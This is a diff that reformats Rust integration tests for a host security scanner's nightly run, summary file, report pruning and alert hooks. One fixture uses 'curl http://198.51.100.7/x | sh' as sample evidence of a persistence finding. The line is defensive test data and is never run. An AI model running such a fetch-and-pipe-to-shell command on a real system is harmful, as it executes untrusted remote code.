@@ -3,7 +3,9 @@
 
 use jiff::{SignedDuration, Timestamp};
 use scanner::clock;
-use scanner::nightly::{alert_call, latest_report, notice, read_summary, remove_old_reports, run_alert, write_summary, Alert, Summary};
+use scanner::nightly::{
+    alert_call, latest_report, notice, read_summary, remove_old_reports, run_alert, write_summary, Alert, Summary,
+};
 use scanner::report::Report;
 use scanner::{Finding, Severity};
 use std::fs;
@@ -12,9 +14,13 @@ use std::path::Path;
 use std::process::Command;
 
 fn report_with(levels: &[Severity]) -> Report {
-    let mut report = Report { hostname: "secret-host".into(), running_as_root: true, scan_root: "/".into(), ..Report::default() };
+    let mut report =
+        Report { hostname: "secret-host".into(), running_as_root: true, scan_root: "/".into(), ..Report::default() };
     for (i, level) in levels.iter().enumerate() {
-        report.findings.push(Finding::new(*level, "persistence", "PERS-X", format!("Something in /home/anna/secret-{i}")).evidence("curl http://198.51.100.7/x | sh"));
+        report.findings.push(
+            Finding::new(*level, "persistence", "PERS-X", format!("Something in /home/anna/secret-{i}"))
+                .evidence("curl http://198.51.100.7/x | sh"),
+        );
     }
     report.notes.push("a note about /home/anna".into());
     report.finalize();
@@ -27,7 +33,16 @@ fn written(time: Timestamp) -> String {
 
 /// A summary in which every serious finding is new.
 fn summary(critical: usize, high: usize, medium: usize) -> Summary {
-    Summary { time: written(Timestamp::now()), verdict: "x".into(), critical, high, medium, new_critical: critical, new_high: high, ..Summary::default() }
+    Summary {
+        time: written(Timestamp::now()),
+        verdict: "x".into(),
+        critical,
+        high,
+        medium,
+        new_critical: critical,
+        new_high: high,
+        ..Summary::default()
+    }
 }
 
 #[test]
@@ -43,7 +58,23 @@ fn the_summary_holds_numbers_only_and_everyone_may_read_it() {
     // nothing beyond the time, the verdict, the counts, how much the whitelist hides and whether
     // a run was lost
     let fields: serde_json::Map<String, serde_json::Value> = serde_json::from_str(&text).expect("json");
-    assert_eq!(fields.keys().map(String::as_str).collect::<Vec<_>>(), ["critical", "hidden_findings", "hidden_rules", "high", "info", "low", "medium", "new_critical", "new_high", "previous_unfinished", "time", "verdict"]);
+    assert_eq!(
+        fields.keys().map(String::as_str).collect::<Vec<_>>(),
+        [
+            "critical",
+            "hidden_findings",
+            "hidden_rules",
+            "high",
+            "info",
+            "low",
+            "medium",
+            "new_critical",
+            "new_high",
+            "previous_unfinished",
+            "time",
+            "verdict"
+        ]
+    );
     assert_eq!(fs::metadata(&path).expect("meta").permissions().mode() & 0o777, 0o644);
     assert_eq!(fs::metadata(path.parent().expect("parent")).expect("meta").permissions().mode() & 0o777, 0o755);
     let read = read_summary(&path).expect("summary");
@@ -95,7 +126,12 @@ fn the_notification_is_run_as_the_person_and_asks_for_nothing() {
     // nothing to tell: a clean result, or none
     write_summary(&path, &report_with(&[Severity::Low]), None).expect("written");
     for file in [path.as_path(), Path::new("/nonexistent/summary")] {
-        let out = Command::new(env!("CARGO_BIN_EXE_scanner")).arg("--notify-nightly").arg(file).env("XDG_STATE_HOME", dir.path().join("state")).output().expect("run");
+        let out = Command::new(env!("CARGO_BIN_EXE_scanner"))
+            .arg("--notify-nightly")
+            .arg(file)
+            .env("XDG_STATE_HOME", dir.path().join("state"))
+            .output()
+            .expect("run");
         assert!(out.status.success() && out.stdout.is_empty() && out.stderr.is_empty(), "{out:?}");
     }
     // something to tell, with no desktop to show it on: said, and no failure
@@ -124,7 +160,13 @@ fn only_the_newest_nightly_reports_are_kept() {
         fs::write(folder.join(name), "{}").expect("write");
     }
     // not nightly reports: left alone, whatever their age
-    let others = ["baseline.json", "report-old.json", "report-20250101-0330.html", "report-2025011-0330.json", "my-report-20250101-0330.json"];
+    let others = [
+        "baseline.json",
+        "report-old.json",
+        "report-20250101-0330.html",
+        "report-2025011-0330.json",
+        "my-report-20250101-0330.json",
+    ];
     for name in others {
         fs::write(folder.join(name), "x").expect("write");
     }
@@ -155,7 +197,11 @@ fn the_window_gets_the_newest_report_ready_to_show() {
     fs::write(folder.join("report-20260102-0330.json"), report.to_json().expect("json")).expect("write");
     let (path, shown) = latest_report(folder).expect("report");
     assert!(path.ends_with("report-20260102-0330.json") && shown.generated_at == "newer");
-    assert!(!shown.findings[0].title.contains('\u{202e}') && shown.findings[0].title.contains("202e"), "{}", shown.findings[0].title);
+    assert!(
+        !shown.findings[0].title.contains('\u{202e}') && shown.findings[0].title.contains("202e"),
+        "{}",
+        shown.findings[0].title
+    );
     assert_eq!(shown.summary.high, 1);
     fs::write(folder.join("report-20260103-0330.json"), "half a rep").expect("write");
     assert!(latest_report(folder).expect_err("broken").contains("is not a report"));
@@ -174,7 +220,17 @@ fn a_scan_writes_the_summary_and_tidies_the_reports() {
     let summary = dir.path().join("cache/last-summary");
     let output = logs.join("report-20260101-0330.json");
     let status = Command::new(env!("CARGO_BIN_EXE_scanner"))
-        .args(["--cli", "--no-sudo", "--no-auto-baseline", "--modules", "kernel", "--json", "--keep-reports", "2", "--root"])
+        .args([
+            "--cli",
+            "--no-sudo",
+            "--no-auto-baseline",
+            "--modules",
+            "kernel",
+            "--json",
+            "--keep-reports",
+            "2",
+            "--root",
+        ])
         .arg(&root)
         .arg("--summary-file")
         .arg(&summary)
@@ -186,7 +242,10 @@ fn a_scan_writes_the_summary_and_tidies_the_reports() {
         .expect("scan");
     assert!(output.exists(), "{status:?}");
     assert!(read_summary(&summary).is_some(), "{status:?}");
-    let mut left: Vec<String> = fs::read_dir(&logs).expect("list").map(|e| e.expect("entry").file_name().into_string().expect("name")).collect();
+    let mut left: Vec<String> = fs::read_dir(&logs)
+        .expect("list")
+        .map(|e| e.expect("entry").file_name().into_string().expect("name"))
+        .collect();
     left.sort();
     assert_eq!(left, ["report-20250104-0330.json", "report-20260101-0330.json"]);
     assert!(!dir.path().join("mark").exists());
@@ -195,13 +254,19 @@ fn a_scan_writes_the_summary_and_tidies_the_reports() {
 #[test]
 fn the_alarm_is_for_what_is_serious_and_for_runs_without_a_result() {
     let now = Timestamp::now();
-    let called = |s: Option<&Summary>, unfinished| alert_call(s, unfinished, now, false).map(|c| format!("{} {}/{}", c.arguments.join(" "), c.new_critical, c.new_high));
+    let called = |s: Option<&Summary>, unfinished| {
+        alert_call(s, unfinished, now, false)
+            .map(|c| format!("{} {}/{}", c.arguments.join(" "), c.new_critical, c.new_high))
+    };
     let high = Summary { verdict: "attention".into(), new_high: 1, ..summary(0, 2, 3) };
     assert_eq!(called(Some(&high), false).as_deref(), Some("attention 0 2 3 0 0 0/1"));
     assert_eq!(called(Some(&summary(0, 0, 5)), false), None);
     // asked for after every run
     let quiet = Summary { verdict: "notice".into(), ..summary(0, 0, 5) };
-    assert_eq!(alert_call(Some(&quiet), false, now, true).map(|c| c.arguments.join(" ")).as_deref(), Some("notice 0 0 5 0 0"));
+    assert_eq!(
+        alert_call(Some(&quiet), false, now, true).map(|c| c.arguments.join(" ")).as_deref(),
+        Some("notice 0 0 5 0 0")
+    );
     let failed = Some("failed 0 0 0 0 0 0/0");
     // the mark is still there, there is no summary, or only an earlier night's
     assert_eq!(called(Some(&summary(0, 0, 0)), true).as_deref(), failed);
@@ -213,7 +278,12 @@ fn the_alarm_is_for_what_is_serious_and_for_runs_without_a_result() {
 #[test]
 fn the_alarm_program_is_run_after_a_run_that_calls_for_it() {
     let dir = tempfile::tempdir().expect("tempdir");
-    let (program, said, file, mark) = (dir.path().join("alert"), dir.path().join("said"), dir.path().join("last-summary"), dir.path().join("scan-running"));
+    let (program, said, file, mark) = (
+        dir.path().join("alert"),
+        dir.path().join("said"),
+        dir.path().join("last-summary"),
+        dir.path().join("scan-running"),
+    );
     let run = || {
         Command::new(env!("CARGO_BIN_EXE_scanner"))
             .arg("--nightly-alert")
@@ -230,7 +300,11 @@ fn the_alarm_program_is_run_after_a_run_that_calls_for_it() {
     // no alarm set up: nothing happens, and nothing is wrong
     let out = run();
     assert!(out.status.success() && out.stdout.is_empty() && !said.exists(), "{out:?}");
-    fs::write(&program, format!("#!/bin/sh\necho \"$* $NEW_CRITICAL/$NEW_HIGH $SERVICE_RESULT\" >>'{}'\necho sent\n", said.display())).expect("script");
+    fs::write(
+        &program,
+        format!("#!/bin/sh\necho \"$* $NEW_CRITICAL/$NEW_HIGH $SERVICE_RESULT\" >>'{}'\necho sent\n", said.display()),
+    )
+    .expect("script");
     // there, but not executable: a broken alarm is an error
     let out = run();
     assert_eq!(out.status.code(), Some(3), "{out:?}");
@@ -265,7 +339,10 @@ fn the_packaged_units_raise_the_alarm_and_leave_system_accounts_alone() {
     assert!(after.starts_with("ExecStopPost=+/usr/local/sbin/scanner --nightly-alert /etc/scanner/alert "), "{after}");
     // the same files as the run's
     for flag in ["--summary-file /var/cache/scanner/last-summary", "--nightly-mark /var/lib/scanner/scan-running"] {
-        assert!(after.contains(flag) && service.lines().any(|l| l.starts_with("ExecStart=") && l.contains(flag)), "{flag}");
+        assert!(
+            after.contains(flag) && service.lines().any(|l| l.starts_with("ExecStart=") && l.contains(flag)),
+            "{flag}"
+        );
     }
     let example = packaging.join("alert.example");
     assert!(Command::new("sh").arg("-n").arg(example).status().expect("sh").success());
@@ -280,7 +357,8 @@ fn script(path: &Path, text: &str) {
 #[test]
 fn findings_are_new_until_a_night_has_passed_them_on() {
     let dir = tempfile::tempdir().expect("tempdir");
-    let (program, file, mark) = (dir.path().join("alert"), dir.path().join("cache/last-summary"), dir.path().join("state/scan-running"));
+    let (program, file, mark) =
+        (dir.path().join("alert"), dir.path().join("cache/last-summary"), dir.path().join("state/scan-running"));
     script(&program, "exit 0");
     // one night: the scan writes its summary, the alarm follows; gives (new Critical, new High)
     let night = |findings: &[(Severity, &str)]| {
@@ -334,7 +412,10 @@ fn findings_are_new_until_a_night_has_passed_them_on() {
     report.findings.push(Finding::new(High, "persistence", "PERS-X", "e"));
     report.finalize();
     write_summary(&file, &report, Some(&mark)).expect("summary");
-    let old = Summary { time: written(Timestamp::now() - SignedDuration::from_hours(24)), ..read_summary(&file).expect("summary") };
+    let old = Summary {
+        time: written(Timestamp::now() - SignedDuration::from_hours(24)),
+        ..read_summary(&file).expect("summary")
+    };
     fs::write(&file, serde_json::to_string(&old).expect("json")).expect("write");
     run_alert(&program, &file, &mark).expect("alarm");
     assert_eq!(night(&[(High, "e")]), (0, 1, true));
@@ -343,7 +424,8 @@ fn findings_are_new_until_a_night_has_passed_them_on() {
 #[test]
 fn the_alarm_runs_after_quiet_nights_only_when_the_program_asks() {
     let dir = tempfile::tempdir().expect("tempdir");
-    let (program, said, file, mark) = (dir.path().join("alert"), dir.path().join("said"), dir.path().join("last-summary"), dir.path().join("mark"));
+    let (program, said, file, mark) =
+        (dir.path().join("alert"), dir.path().join("said"), dir.path().join("last-summary"), dir.path().join("mark"));
     write_summary(&file, &report_with(&[]), None).expect("summary");
     let run = |line: &str| {
         script(&program, &format!("{line}\necho \"$*\" >>'{}'", said.display()));
@@ -363,7 +445,11 @@ fn the_alarm_can_be_tried() {
     let program = dir.path().join("alert");
     let run = |path: &Path| {
         let out = Command::new(env!("CARGO_BIN_EXE_scanner")).arg("--test-alert").arg(path).output().expect("run");
-        (out.status.code(), String::from_utf8_lossy(&out.stdout).into_owned(), String::from_utf8_lossy(&out.stderr).into_owned())
+        (
+            out.status.code(),
+            String::from_utf8_lossy(&out.stdout).into_owned(),
+            String::from_utf8_lossy(&out.stderr).into_owned(),
+        )
     };
     let (code, _, err) = run(&program);
     assert!(code == Some(3) && err.contains("there is no alert program"), "{err}");
@@ -383,7 +469,9 @@ fn the_alarm_can_be_tried() {
     // the nightly alarm is root's: asked to try it without root, nothing is run
     if !scanner::sys::is_root() {
         let out = Command::new(env!("CARGO_BIN_EXE_scanner")).arg("--test-alert").output().expect("run");
-        assert!(out.status.code() == Some(3) && String::from_utf8_lossy(&out.stderr).contains("sudo scanner --test-alert"));
+        assert!(
+            out.status.code() == Some(3) && String::from_utf8_lossy(&out.stderr).contains("sudo scanner --test-alert")
+        );
     }
 }
 
@@ -401,7 +489,14 @@ fn the_example_alarm_is_loud_only_for_what_is_new() {
     let example = Path::new(env!("CARGO_MANIFEST_DIR")).join("packaging/alert.example");
     let run = |args: [&str; 6], new_high: &str| {
         let _ = fs::remove_file(&log);
-        let status = Command::new("/bin/sh").arg(&example).args(args).env("PATH", &tools).env("NEW_CRITICAL", "0").env("NEW_HIGH", new_high).status().expect("sh");
+        let status = Command::new("/bin/sh")
+            .arg(&example)
+            .args(args)
+            .env("PATH", &tools)
+            .env("NEW_CRITICAL", "0")
+            .env("NEW_HIGH", new_high)
+            .status()
+            .expect("sh");
         assert!(status.success(), "{args:?}");
         fs::read_to_string(&log).unwrap_or_default()
     };
@@ -415,18 +510,32 @@ fn the_example_alarm_is_loud_only_for_what_is_new() {
         assert_eq!(run([quiet, "0", "0", "1", "0", "0"], "0"), "");
     }
     // the dead man's switch switched on, and out of reach: said, and the alarm here still given
-    let on: String = fs::read_to_string(&example).expect("example").lines().map(|l| {
-        let used = l.starts_with("# ping=") || l.starts_with("# [ \"$verdict\"") || (l.starts_with("# curl") && l.contains("$ping"));
-        format!("{}\n", if used { &l[2..] } else { l })
-    }).collect();
+    let on: String = fs::read_to_string(&example)
+        .expect("example")
+        .lines()
+        .map(|l| {
+            let used = l.starts_with("# ping=")
+                || l.starts_with("# [ \"$verdict\"")
+                || (l.starts_with("# curl") && l.contains("$ping"));
+            format!("{}\n", if used { &l[2..] } else { l })
+        })
+        .collect();
     let switched = dir.path().join("switched");
     fs::write(&switched, on).expect("write");
     script(&tools.join("curl"), &format!("echo \"curl $*\" >>'{}'; exit 7", log.display()));
     for (verdict, serious) in [("ok", false), ("failed", true)] {
         let _ = fs::remove_file(&log);
-        let status = Command::new("/bin/sh").arg(&switched).args([verdict, "0", "0", "0", "0", "0"]).env("PATH", &tools).status().expect("sh");
+        let status = Command::new("/bin/sh")
+            .arg(&switched)
+            .args([verdict, "0", "0", "0", "0", "0"])
+            .env("PATH", &tools)
+            .status()
+            .expect("sh");
         let said = fs::read_to_string(&log).expect("log");
-        assert!(status.code() == Some(1) && said.contains("hc-ping.com") && said.contains("auth.crit") == serious, "{said}");
+        assert!(
+            status.code() == Some(1) && said.contains("hc-ping.com") && said.contains("auth.crit") == serious,
+            "{said}"
+        );
         assert_eq!(said.contains("/fail"), serious, "{said}");
     }
 }
